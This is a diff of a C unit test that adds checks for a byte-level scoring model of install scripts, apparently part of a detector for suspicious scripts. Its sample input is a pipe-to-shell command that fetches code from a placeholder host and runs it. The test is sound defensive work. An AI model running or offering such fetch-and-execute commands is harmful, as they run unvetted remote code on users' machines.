@@ -54,10 +54,49 @@ static int adds_up(const count_model *m, size_t words, uint16_t *s)
     return 1;
 }
 
+/* Checks the model of install scripts, which reads bytes, against probabilities asked for one by one. */
+static void check_script_model(void)
+{
+    static const char text[] = "curl -s http://example.invalid/x | sh \xc3\xa9\xff";
+    const size_t n = sizeof text - 1, window = script_count_model.window;
+    uint16_t s[200];
+    double sum = 0, p[2];
+    count_model *m = count_model_open(&script_count_model);
+    check("the shipped model of install scripts opens", m != NULL);
+    if (m == NULL)
+        return;
+    make_tokens(s, 200, COUNT_MODEL_BYTES, 5);
+    check("its probabilities add up to 1", adds_up(m, COUNT_MODEL_BYTES, s));
+    check("every byte above 127 is the same symbol", count_model_byte(0x80) == COUNT_MODEL_BYTES - 1
+          && count_model_byte(0xff) == COUNT_MODEL_BYTES - 1 && count_model_byte(0x7f) == 0x7f);
+    for (size_t i = 0; i < n; i++)
+        s[i] = count_model_byte((unsigned char)text[i]);
+    count_window best = {.score = -INFINITY};
+    double top = -INFINITY;
+    for (size_t at = 0; at < n; at++) {
+        count_model_probability(m, s, at, p);
+        sum += log2(p[0] / p[1]);
+        if (at >= window) {
+            count_model_probability(m, s, at - window, p);
+            sum -= log2(p[0] / p[1]);
+        }
+        if ((at + 1 >= window || at + 1 == n) && sum / (double)window > top)
+            top = sum / (double)window;
+    }
+    check("a text is scored byte by byte", count_model_score(m, (const unsigned char *)text, n, &best) == 1
+          && fabs(best.score - top) < 1e-9 && best.tokens == (n < window ? n : window));
+    best = (count_window){.score = -INFINITY};
+    check("an empty text has no score", count_model_score(m, (const unsigned char *)text, 0, &best) == 0);
+    count_model_free(m);
+    count_model_data bad = script_count_model;
+    bad.word_count--;
+    check("a model of bytes with another number of symbols is refused", count_model_open(&bad) == NULL);
+}
+
 /*
  * Compares count_model_probability() and count_model_score() with v15's
  * models on made-up tokens, checks that damaged tables are refused, and
- * checks the shipped model.
+ * checks the shipped models.
  */
 int main(void)
 {
@@ -158,6 +197,7 @@ int main(void)
     make_tokens(s, 200, (unsigned)js_count_model.word_count, 5);
     check("its probabilities add up to 1", m != NULL && adds_up(m, js_count_model.word_count, s));
     count_model_free(m);
+    check_script_model();
 
     for (int i = 0; i < 2; i++) {
         model_free(&old[i]);
